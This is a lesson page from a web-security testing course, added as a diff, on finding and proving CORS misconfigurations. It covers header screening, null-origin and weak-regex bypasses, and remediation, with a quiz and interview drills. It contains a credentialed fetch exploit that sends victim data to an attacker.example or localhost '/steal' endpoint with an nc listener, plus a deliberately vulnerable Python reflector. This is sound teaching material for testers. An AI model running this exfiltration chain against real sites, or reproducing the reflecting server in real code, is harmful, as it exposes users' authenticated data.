@@ -1,0 +1,334 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>11.4 · WSTG-CLNT-07 · Cross-origin resource sharing (CORS)</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 11 · Client-side</a>
+  <span>›</span><span>Lesson 11.4</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 11 · Client-side · Lesson 11.4 · WSTG-CLNT-07</p>
+<h1>Cross-origin resource sharing (CORS)</h1>
+<p class="subtitle">A relaxation of the same-origin policy — and every relaxation is a door.</p>
+<div class="meta">
+  <span><b>Time</b> ~40 min</span>
+  <span><b>You'll be able to</b> read CORS response headers, find the misconfigurations that let another origin read sensitive data, and prove it with a fetch exploit</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/15-Client-side/07-Cross_Origin_Resource_Sharing/">WSTG 15.7</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> CORS misconfigurations are common, quick to find, and often High — a server that reflects any <code>Origin</code> and allows credentials lets an attacker's site read a logged-in victim's data. The tells are two response headers, so you can screen for it on every API in seconds.
+  <strong>Interviews:</strong> "What's the difference between CORS and CSRF?" and "why is <code>Access-Control-Allow-Origin: *</code> with credentials impossible?" are staple questions — this lesson is the precise answer.
+  <strong>OSCP / engagements:</strong> a reflected-origin CORS bug plus a logged-in session is a clean data-exfiltration proof of concept that reads like a textbook finding.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (11.3 &amp; 11.1)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>The same-origin policy stops a script on <code>evil.com</code> from reading a response from <code>bank.com</code>. What does CORS do to that rule?</li>
+    <li>Who <em>decides</em> whether a cross-origin response can be read — the browser or the server's headers?</li>
+    <li>Why can an attacker spoof the <code>Origin</code> header outside a browser, yet still not rely on that to bypass CORS in a victim's browser?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. CORS is a controlled <em>relaxation</em> of it — the server can opt specific origins in to reading its responses via response headers. 2. The server's response headers declare the policy, but the <em>browser</em> enforces it — it decides whether to expose the response to the calling script based on <code>Access-Control-Allow-Origin</code> (and credentials). 3. The browser sets <code>Origin</code> itself and forbids script from changing it, so in a real victim's browser the attacker can't forge it; a proxy can spoof it, but that proxy isn't the victim's authenticated session.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: the server opts origins in, the browser enforces it</h2>
+<p><a href="https://wstg.owasp.org/latest/15-Client-side/07-Cross_Origin_Resource_Sharing/">CORS lets a browser make cross-origin requests with <code>fetch()</code> and <code>XMLHttpRequest</code> in a controlled way</a> — a relaxation of the same-origin policy. The browser always sends an <code>Origin</code> header; <a href="https://wstg.owasp.org/latest/15-Client-side/07-Cross_Origin_Resource_Sharing/">the <code>Origin</code> header cannot be changed from JavaScript because the browser forbids it</a>, though a proxy outside the browser can spoof it, so the server must still protect sensitive data with real controls. The server answers with <strong><code>Access-Control-Allow-Origin</code> (ACAO)</strong> — a single origin, <code>null</code>, or <code>*</code> — to say who may read the response, and <strong><code>Access-Control-Allow-Credentials</code> (ACAC)</strong> to say whether the browser may read it when cookies are sent. From a testing angle the bugs are predictable: <a href="https://wstg.owasp.org/latest/15-Client-side/07-Cross_Origin_Resource_Sharing/">a <code>*</code> wildcard on sensitive data, or a server that reflects the request's <code>Origin</code> back without checking it</a>. The recurring question: <em>can an origin I control get the browser to hand it a logged-in victim's response?</em></p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it top to bottom on every target.</p>
+<div class="method">
+  <div class="mhead">Test CORS configuration — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Identify endpoints that implement CORS and confirm the configuration is secure — that no attacker-controllable origin can read responses containing sensitive data, especially with credentials.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>The response headers <code>Access-Control-Allow-Origin</code>, <code>Access-Control-Allow-Credentials</code>, <code>Access-Control-Allow-Methods/Headers</code>, <code>Access-Control-Max-Age</code>, <code>Access-Control-Expose-Headers</code>, and the preflight <code>OPTIONS</code> for non-simple requests. Look on API endpoints that return user data or tokens. Also check client JS for URLs passed to <code>fetch()</code>/<code>XHR</code> without validation.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>Send the request with an <code>Origin</code> you control (<code>Origin: https://attacker.example</code>) and read the response headers. If ACAO comes back as your exact origin — or as <code>*</code> on sensitive data — that's the signal to escalate.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>Try the <code>null</code> origin (<code>Origin: null</code>) — developers allow-list it for local/dev and it can be forced from a sandboxed <code>iframe</code>. Probe weak allow-list logic: a prefix/suffix match (<code>Origin: https://example.com.attacker.com</code> or a trusted substring), a sibling subdomain, or <code>http://</code> vs <code>https://</code>. Check whether a reflected ACAO response also sets <code>Vary: Origin</code> (missing it invites cache poisoning across origins). Note whether <code>Access-Control-Allow-Credentials: true</code> accompanies the reflected origin.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>Host a page on an origin you control that does <code>fetch(target, {credentials:"include"})</code> and sends the response to your server. Load it while authenticated to the target and show the victim's data arriving. That end-to-end read — not just the header — is the finding. For a <code>null</code>-origin bug, trigger it from a sandboxed <code>iframe</code>.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>A public API deliberately set to <code>*</code> with no credentials and no sensitive data (by design); a reflected origin where the endpoint returns nothing sensitive; a server that <em>echoes</em> an origin but does not set <code>ACAC: true</code>, so the browser won't expose a credentialed response; and the impossible combination <code>ACAO: *</code> with <code>ACAC: true</code>, which browsers reject — a server that tries it simply won't let credentialed reads through.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>Sensitive endpoints either don't enable CORS, or allow only a fixed allow-list of trusted origins matched exactly (full origin, anchored), never reflect arbitrary origins, don't allow <code>null</code>, and set <code>Vary: Origin</code>. Wildcards appear only on genuinely public, credential-free data. Then the CORS policy is sound — record it and move on.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>A reflected-origin-plus-credentials or allow-listed-<code>null</code> misconfiguration lets any site the victim visits read their authenticated responses — account data, tokens, PII — a cross-origin data breach. A wildcard on data protected only by network location (IP/firewall) exposes it to any origin. It can also open code-injection paths when <code>fetch</code>-ed data is written unsafely to the DOM.</div></div>
+</div>
+
+<h2><span class="num">03</span>The header pair, and the misconfigurations</h2>
+<p>Two response headers carry the whole decision. Read them together:</p>
+<table>
+  <thead><tr><th>Response headers you see</th><th>Verdict</th></tr></thead>
+  <tbody>
+    <tr><td><code>ACAO: https://attacker.example</code> (reflects your Origin) + <code>ACAC: true</code></td><td><b>Vulnerable</b> — any site can read the victim's credentialed data</td></tr>
+    <tr><td><code>ACAO: null</code> + <code>ACAC: true</code></td><td><b>Vulnerable</b> — forceable from a sandboxed <code>iframe</code></td></tr>
+    <tr><td><code>ACAO: *</code> on sensitive data (no credentials)</td><td><b>Risky</b> — any origin reads it; dangerous if "protected" only by IP/firewall</td></tr>
+    <tr><td><code>ACAO: *</code> on public, non-sensitive data</td><td>By design for a public API — note, don't over-report</td></tr>
+    <tr><td><code>ACAO: https://trusted.example</code> (fixed, exact, not reflected)</td><td>Sound — a single allow-listed origin</td></tr>
+  </tbody>
+</table>
+<p class="muted">WSTG stresses two hard rules. <a href="https://wstg.owasp.org/latest/15-Client-side/07-Cross_Origin_Resource_Sharing/"><code>Access-Control-Allow-Origin</code> holds a single origin, <code>null</code>, or <code>*</code> — never a list</a>, which is <em>why</em> servers that support several origins reflect the request's <code>Origin</code> back, and reflection is the bug. And <a href="https://wstg.owasp.org/latest/15-Client-side/07-Cross_Origin_Resource_Sharing/"><code>ACAO: *</code> cannot be combined with <code>ACAC: true</code></a> — so credentialed cross-origin reads require a specific origin, which is exactly why attackers hunt for reflection or an allow-listed <code>null</code>.</p>
+
+<h3>The weak dynamic allow-list</h3>
+<pre><code><span class="c">// a common "allow all our subdomains" check — note the missing anchor</span>
+if (preg_match('|\.example\.com|', $_SERVER['HTTP_ORIGIN'])) {   <span class="c">// no trailing $</span>
+    header("Access-Control-Allow-Origin: {$_SERVER['HTTP_ORIGIN']}");
+}
+<span class="c"># beaten by: Origin: https://example.com.attacker.com  → reflected and allowed</span></code></pre>
+<p class="explain">An unanchored regex (or a plain "contains <code>example.com</code>" check) also matches <code>example.com.attacker.com</code> and <code>notexample.com</code>. The check must be on the <code>Origin</code> request header, matched against a full, anchored allow-list — exactly the partial-match trap you saw in trusted-domain email checks back in the Identity chapter.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="A cross-origin fetch, the server's CORS decision, and whether the browser exposes the response to the attacker's script">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">CORS: who gets to read the response</text>
+
+  <g>
+    <rect x="24" y="44" width="150" height="60" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="99" y="66" text-anchor="middle" font-weight="700">attacker.example</text>
+    <text x="99" y="82" text-anchor="middle" fill="var(--muted)" font-size="10">fetch(victim,</text>
+    <text x="99" y="95" text-anchor="middle" fill="var(--muted)" font-size="10">{credentials:"include"})</text>
+  </g>
+  <text x="188" y="78" text-anchor="middle" fill="var(--muted)">→</text>
+  <g>
+    <rect x="202" y="44" width="150" height="60" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="277" y="62" text-anchor="middle" font-weight="700">victim.site</text>
+    <text x="277" y="78" text-anchor="middle" fill="var(--muted)" font-size="10">reads Origin header,</text>
+    <text x="277" y="91" text-anchor="middle" fill="var(--muted)" font-size="10">sets ACAO / ACAC</text>
+  </g>
+  <text x="366" y="78" text-anchor="middle" fill="var(--muted)">→</text>
+  <g>
+    <rect x="380" y="44" width="236" height="60" rx="6" fill="var(--accent)" opacity="0.10" stroke="var(--accent)"/>
+    <text x="498" y="62" text-anchor="middle" font-weight="700">Browser decides</text>
+    <text x="498" y="78" text-anchor="middle" fill="var(--muted)" font-size="10">does ACAO match caller's origin?</text>
+    <text x="498" y="91" text-anchor="middle" fill="var(--muted)" font-size="10">if yes (+ACAC for creds) → expose</text>
+  </g>
+
+  <g>
+    <rect x="60" y="134" width="245" height="90" rx="6" fill="none" stroke="var(--bad)" opacity="0.7"/>
+    <text x="182" y="156" text-anchor="middle" font-weight="700" fill="var(--bad)">Vulnerable</text>
+    <text x="182" y="176" text-anchor="middle" fill="var(--muted)" font-size="10.5">ACAO: https://attacker.example</text>
+    <text x="182" y="192" text-anchor="middle" fill="var(--muted)" font-size="10.5">ACAC: true  (reflected)</text>
+    <text x="182" y="212" text-anchor="middle" fill="var(--muted)" font-size="10.5">→ attacker script reads victim data</text>
+  </g>
+  <g>
+    <rect x="335" y="134" width="245" height="90" rx="6" fill="none" stroke="var(--ok)" opacity="0.7"/>
+    <text x="457" y="156" text-anchor="middle" font-weight="700" fill="var(--ok)">Sound</text>
+    <text x="457" y="176" text-anchor="middle" fill="var(--muted)" font-size="10.5">ACAO: one exact allow-listed</text>
+    <text x="457" y="192" text-anchor="middle" fill="var(--muted)" font-size="10.5">origin, never reflected, +Vary:Origin</text>
+    <text x="457" y="212" text-anchor="middle" fill="var(--muted)" font-size="10.5">* only on public, creds-free data</text>
+  </g>
+
+  <text x="320" y="252" text-anchor="middle" fill="var(--muted)" font-size="11">Remember: ACAO:* and ACAC:true cannot coexist — credentialed reads need a specific origin,</text>
+  <text x="320" y="268" text-anchor="middle" fill="var(--muted)" font-size="11">which is why attackers hunt for reflection or an allow-listed null.</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — probe and prove a CORS misconfiguration</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>You'll screen real headers with <code>curl.exe</code> from Windows, then stand up a deliberately-vulnerable reflector in WSL so you can run the full exfiltration chain safely. Keep DevTools open to watch the preflight. Juice Shop's APIs are handy for seeing <em>normal</em> CORS headers; the PortSwigger CORS labs are where you exploit a live reflected-origin bug end to end.</p></div>
+
+<ol class="steps">
+  <li><b>Screen an endpoint for CORS headers</b>
+<pre><code><span class="c"># send an attacker Origin and show only the response headers</span>
+curl.exe -s -D - -o NUL -H "Origin: https://attacker.example" http://localhost:3000/rest/user/whoami</code></pre>
+<p class="explain"><code>-D -</code> dumps response headers; <code>-o NUL</code> discards the body. You're looking for <code>Access-Control-Allow-Origin</code> echoing your attacker origin and whether <code>Access-Control-Allow-Credentials: true</code> is present. Do this on every data-returning API — it's a 1-second screen.</p></li>
+
+  <li><b>Stand up a vulnerable reflector to practise against</b>
+<pre><code><span class="c"># in WSL: a tiny server that reflects Origin AND allows credentials (the bug)</span>
+printf '%s' 'from http.server import *
+class H(BaseHTTPRequestHandler):
+ def do_GET(s):
+  o=s.headers.get("Origin","")
+  s.send_response(200);s.send_header("Access-Control-Allow-Origin",o)
+  s.send_header("Access-Control-Allow-Credentials","true");s.end_headers()
+  s.wfile.write(b"{\"secret\":\"VICTIM-DATA\"}")
+HTTPServer(("127.0.0.1",7000),H).serve_forever()' &gt; ~/corsvuln.py &amp;&amp; python3 ~/corsvuln.py</code></pre>
+<p class="explain">This reflects whatever <code>Origin</code> it receives and sets <code>ACAC: true</code> — the exact reflected-origin-plus-credentials bug. Now you have a safe target that behaves like a real misconfiguration.</p></li>
+
+  <li><b>Confirm reflection and the null-origin case</b>
+<pre><code><span class="c"># reflected origin</span>
+curl.exe -s -D - -o NUL -H "Origin: https://attacker.example" http://localhost:7000/
+<span class="c"># null origin (developers often allow-list this)</span>
+curl.exe -s -D - -o NUL -H "Origin: null" http://localhost:7000/</code></pre>
+<p class="explain">Both come back with <code>ACAO</code> equal to the origin you sent and <code>ACAC: true</code>. That pairing is the finding's signature — the server has told the browser "let <em>that</em> origin read my credentialed response."</p></li>
+
+  <li><b>Build the fetch exploit page</b>
+<pre><code><span class="c"># a page on an origin you control that reads the victim response and exfiltrates it</span>
+printf '%s' '&lt;script&gt;fetch("http://localhost:7000/",{credentials:"include"}).then(r=&gt;r.text()).then(d=&gt;fetch("http://localhost:9001/steal?d="+encodeURIComponent(d)))&lt;/script&gt;' &gt; ~/clnt/cors.html</code></pre>
+<p class="explain"><code>credentials:"include"</code> makes the browser send the victim's cookies; because the server reflects your origin and allows credentials, the browser lets your script <em>read</em> the response — which you then forward to your listener (<code>nc -lvnp 9001</code> in another tab).</p></li>
+
+  <li><b>Run the chain and confirm the read</b>
+<pre><code><span class="c"># serve cors.html and load it in the browser while "logged in" to the target</span>
+cd ~/clnt &amp;&amp; python3 -m http.server 8080
+<span class="c"># browse to http://localhost:8080/cors.html, then watch the nc listener</span></code></pre>
+<p class="explain">Your listener receives <code>/steal?d=%7B%22secret%22%3A%22VICTIM-DATA%22%7D</code> — the victim's response, read cross-origin. That end-to-end read is the proof, not the header alone (beat 5). For a <code>null</code>-origin target you'd deliver the same <code>fetch</code> from a sandboxed <code>iframe</code>.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">You screened the headers, confirmed reflection (and <code>null</code>) with credentials, and proved a cross-origin read of sensitive data. Write it up with the request/response headers and the exfiltrated body. If instead the sensitive endpoints allowed only a fixed, exactly-matched origin (never reflected), rejected <code>null</code>, set <code>Vary: Origin</code>, and used <code>*</code> only on public credential-free data, you'd record "CORS sound — not vulnerable."</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the command / payload</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model='curl.exe -s -D - -o NUL -H "Origin: https://attacker.example" http://localhost:3000/rest/user/whoami'>
+    <p class="task-text"><b>1.</b> Write a command that probes an endpoint for origin reflection by sending an attacker <code>Origin</code> and showing the response headers.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"curl|Invoke-WebRequest", "ok":"Makes the request", "miss":"Use curl.exe"},
+        {"re":"Origin:", "ok":"Sends an Origin header", "miss":"Add -H \"Origin: ...\""},
+        {"re":"attacker|evil|https?://", "ok":"Uses an attacker origin", "miss":"Send an origin you control"},
+        {"re":"-D|-I|--head|--include|-i", "ok":"Shows response headers", "miss":"Dump the response headers (-D - or -i)"} ]
+    </script>
+    <p class="model-note">If the response echoes your origin in <code>ACAO</code> and sets <code>ACAC: true</code>, that's the signal to build the exploit.</p>
+  </div>
+  <div class="task" data-model='curl.exe -s -D - -o NUL -H "Origin: null" http://localhost:7000/'>
+    <p class="task-text"><b>2.</b> Write a command that tests whether the server allow-lists the <code>null</code> origin.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"curl|Invoke-WebRequest", "ok":"Makes the request", "miss":"Use curl.exe"},
+        {"re":"Origin:\\s*null", "ok":"Sends the null origin", "miss":"Send Origin: null"},
+        {"re":"-D|-I|--head|--include|-i", "ok":"Shows response headers", "miss":"Dump the headers to read ACAO/ACAC"} ]
+    </script>
+    <p class="model-note">An allow-listed <code>null</code> is exploitable from a sandboxed <code>iframe</code>, which forces the origin to <code>null</code>.</p>
+  </div>
+  <div class="task" data-model='fetch("https://victim.site/data",{credentials:"include"}).then(r=&gt;r.text()).then(d=&gt;fetch("https://attacker.example/steal?d="+encodeURIComponent(d)))'>
+    <p class="task-text"><b>3.</b> Write the JavaScript exploit that reads the victim's credentialed response cross-origin and exfiltrates it.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"fetch|XMLHttpRequest", "ok":"Makes a cross-origin request", "miss":"Use fetch() to the target"},
+        {"re":"credentials", "ok":"Sends the victim's cookies", "miss":"Set credentials:\"include\" so cookies are sent"},
+        {"re":"attacker|evil|steal", "ok":"Exfiltrates to your server", "miss":"Forward the response to a server you control"} ]
+    </script>
+    <p class="model-note">The read only succeeds because the server reflected your origin with <code>ACAC: true</code>.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="3">
+    <p class="q-text">1. In CORS, who actually enforces whether a cross-origin response can be read?</p>
+    <ol class="q-options">
+      <li>The operating system's firewall</li>
+      <li>The TLS layer during the handshake</li>
+      <li>The browser, based on the server's <code>Access-Control-Allow-Origin</code> header</li>
+      <li>The DNS resolver before the request is sent</li>
+    </ol>
+    <div class="q-explain">The server declares the policy in its headers, but the browser decides whether to expose the response to the calling script based on ACAO (and ACAC for credentials).</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">2. Why can't a server combine <code>Access-Control-Allow-Origin: *</code> with <code>Access-Control-Allow-Credentials: true</code>?</p>
+    <ol class="q-options">
+      <li>Browsers forbid it — credentialed reads require a specific origin, not the wildcard</li>
+      <li>The two headers are byte-for-byte identical, so one overwrites the other</li>
+      <li>The wildcard is only valid over HTTP, and credentials need HTTPS</li>
+      <li>It is allowed, and is in fact the recommended secure configuration</li>
+    </ol>
+    <div class="q-explain">WSTG states the wildcard can't be used with credentials; that restriction is why attackers hunt for a reflected specific origin or an allow-listed <code>null</code>.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">3. You send <code>Origin: https://attacker.example</code> and the response returns <code>ACAO: https://attacker.example</code>, <code>ACAC: true</code>. What does that mean?</p>
+    <ol class="q-options">
+      <li>The server rejected your origin and the request failed</li>
+      <li>The server reflects arbitrary origins with credentials — any site can read the victim's authenticated data</li>
+      <li>The endpoint is a static file with no CORS at all</li>
+      <li>The browser will block the response regardless</li>
+    </ol>
+    <div class="q-explain">Reflecting the request's origin plus allowing credentials tells the browser to let that origin read a credentialed response — the classic high-impact CORS bug.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">4. Why do developers end up reflecting the <code>Origin</code> header in the first place?</p>
+    <ol class="q-options">
+      <li>Because <code>Origin</code> is required by the HTTP specification to be echoed</li>
+      <li>Because reflection makes responses load faster</li>
+      <li>Because browsers refuse requests unless the origin is echoed</li>
+      <li>Because ACAO can hold only one origin, not a list, so to support several they echo back whatever came in</li>
+    </ol>
+    <div class="q-explain">ACAO takes a single origin, <code>null</code>, or <code>*</code> — never a list — so the lazy way to "support many" is to reflect the request origin, which is the bug.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">5. How is the <code>null</code> origin exploited when a server allow-lists it?</p>
+    <ol class="q-options">
+      <li>By sending the request from a different TCP port</li>
+      <li>From a sandboxed <code>iframe</code>, which forces the request's origin to <code>null</code></li>
+      <li>By disabling JavaScript in the victim's browser</li>
+      <li>By renaming the attacker's domain to <code>null.com</code></li>
+    </ol>
+    <div class="q-explain">A sandboxed <code>iframe</code> makes the browser set <code>Origin: null</code>; if the server reflects/allow-lists <code>null</code> with credentials, the attacker reads the response.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">6. <span class="muted">(from 6.5)</span> A candidate says a CORS misconfiguration "is just CSRF." Why is that wrong?</p>
+    <ol class="q-options">
+      <li>CORS bugs let the attacker <em>read</em> the response; CSRF only lets them <em>send</em> a request blindly</li>
+      <li>CORS and CSRF are identical and the terms are interchangeable</li>
+      <li>CSRF can read responses but CORS cannot send requests</li>
+      <li>CORS only affects GET requests and CSRF only affects POST</li>
+    </ol>
+    <div class="q-explain">CSRF rides the victim's session to perform an action but can't read the reply; a CORS read bug exposes the actual response data to the attacker's origin.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">7. <span class="muted">(from 11.3)</span> WSTG also warns CORS can enable code injection. How?</p>
+    <ol class="q-options">
+      <li>By rewriting the server's source files over the network</li>
+      <li>By forcing the browser to downgrade to HTTP</li>
+      <li>When a URL passed to <code>fetch()</code> is attacker-controlled, or the fetched data is written unsafely to the DOM</li>
+      <li>By exhausting the CORS preflight cache</li>
+    </ol>
+    <div class="q-explain">WSTG's input-validation angle: unvalidated <code>fetch</code> targets or unescaped fetched content written to the page turn a CORS flow into XSS — the resource-manipulation link from 11.3.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is CORS, and what problem does it solve?</p>
+  <p class="ivsay">"CORS is a controlled relaxation of the same-origin policy. By default a script on one origin can send a cross-origin request but can't read the response; CORS lets the server opt specific origins in to reading its responses, using headers like <code>Access-Control-Allow-Origin</code> and <code>Access-Control-Allow-Credentials</code>. The server declares the policy, but the browser enforces it — it decides whether to hand the response to the calling script. It solves legitimate cross-origin API access without just tearing the same-origin wall down."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test an API's CORS configuration?</p>
+  <p class="ivsay">"I send the request with an <code>Origin</code> I control and read the response headers. If <code>ACAO</code> reflects my origin — or is <code>*</code> on sensitive data — I escalate: test the <code>null</code> origin, probe the allow-list logic with suffix and substring tricks like <code>example.com.attacker.com</code>, check for a sibling subdomain, and see whether <code>ACAC: true</code> rides along and whether <code>Vary: Origin</code> is set. Then I prove it end to end: a page on my origin does a credentialed <code>fetch</code> to the target while I'm logged in and ships the response to my server. The read is the finding, not the header."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">You see <code>Access-Control-Allow-Origin: *</code> on an endpoint. Is that automatically a finding?</p>
+  <p class="ivsay">"No. A wildcard is fine — intended, even — on a genuinely public API that returns no sensitive data and no credentials, which is the one case WSTG says it's acceptable. It's a finding when the <code>*</code> exposes sensitive data, or when the data is 'protected' only by network location like an IP allow-list, because any origin can now read it. And a wildcard can't be paired with credentials at all, so if I want a credentialed read I need reflection or an allow-listed <code>null</code>. I decide by what the response actually contains."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How should CORS be configured so these attacks fail?</p>
+  <p class="ivsay">"Never reflect the request <code>Origin</code>. Keep a server-side allow-list of trusted origins and match the whole origin exactly, anchored — not a substring or an unanchored regex. Don't allow the <code>null</code> origin. Only enable credentials for those specific trusted origins, never with the wildcard, and set <code>Vary: Origin</code> so caches don't serve one origin's permissive response to another. Reserve <code>*</code> for public, credential-free data. Each rule removes a way for an attacker-controlled origin to be told it may read the response."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">An internal admin API is reachable only from the corporate network but returns <code>ACAO: *</code>. Why care?</p>
+  <p class="ivsay">"Because network location isn't an origin control. If an employee on the corporate network visits my malicious page, their browser can <code>fetch</code> that internal API and — with <code>ACAO: *</code> — read the response, exfiltrating admin data to me, even though I can't reach the API directly. The firewall gave a false sense of safety. I'd demonstrate the cross-origin read from a page the victim loads, rate it on the sensitivity of what leaks, and recommend an exact-match origin allow-list plus real authentication, not reliance on IP scoping."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#clientside">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Run the reflector and the fetch page, then paste your <code>nc</code> output showing the exfiltrated <code>VICTIM-DATA</code>. We'll turn it into a finding with the request/response headers and the proof, and talk through why the wildcard-plus-IP-firewall pattern is a trap.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/15-Client-side/07-Cross_Origin_Resource_Sharing/">WSTG 15.7 — Cross Origin Resource Sharing</a>. ~12 minutes. The "CORS Misconfiguration" subsections (wildcard, dynamic policy, allow-listed <code>null</code>) and the <code>Vary: Origin</code> caching note are the parts that turn a header read into a confirmed finding.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/cors/lab-basic-origin-reflection-attack">CORS vulnerability with basic origin reflection</a> <span class="lvl lvl-A">Apprentice</span> &nbsp;·&nbsp; <a href="https://portswigger.net/web-security/cors/lab-null-origin-whitelisted-attack">CORS vulnerability with trusted null origin</a> <span class="lvl lvl-A">Apprentice</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">No dedicated TryHackMe room maps cleanly to CORS; practise the exploit chain on the PortSwigger labs (free Academy account).</p>
+</div>
+
+<div class="next">
+  <a href="0003-resource-manipulation-client-side-path-traversal.html">← 11.3 · Resource manipulation &amp; client-side path traversal</a>
+  <a href="0005-clickjacking-reverse-tabnabbing.html">Next: 11.5 · Clickjacking &amp; reverse tabnabbing →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
